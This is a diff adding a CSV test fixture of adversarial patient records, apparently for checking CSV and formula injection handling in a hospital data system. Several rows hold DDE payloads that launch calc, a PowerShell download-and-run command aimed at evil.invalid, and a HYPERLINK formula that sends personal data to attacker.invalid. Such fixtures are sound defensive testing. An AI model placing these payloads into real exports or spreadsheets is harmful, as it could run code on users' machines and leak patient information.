@@ -1,0 +1,8 @@
+UHID,PatientName,Address,Phone,Remarks
+ADV-INJ-01,"=cmd|'/C calc'!A0","Mohalla Bazar, Lucknow",9810011223,"Formula DDE injection"
+ADV-INJ-02,"+cmd|'/C powershell IEX(wget http://evil.invalid)'!A0","H.No 12, Sitapur",9810011224,"Plus formula"
+ADV-INJ-03,"-2+3+cmd|'/C calc'!A0","Near Mandir, Hardoi",9810011225,"Minus formula"
+ADV-INJ-04,"@SUM(1+1)*cmd|'/C calc'!A0","Village Rampur",9810011226,"At-sign formula"
+ADV-INJ-05,"=HYPERLINK(""http://attacker.invalid/?s=""&D2,""Ramesh Sharma"")","226001",9810011227,"Exfil formula with PII"
+ADV-INJ-06,"=CONCAT(""CANARY-FORMULA "", ""Priya Nair"")","Bahraich",9810011228,"Split PII inside Excel formula"
+ADV-INJ-07,Unquoted,Comma,In,Address,Shifted,9810011229,Column shift attack
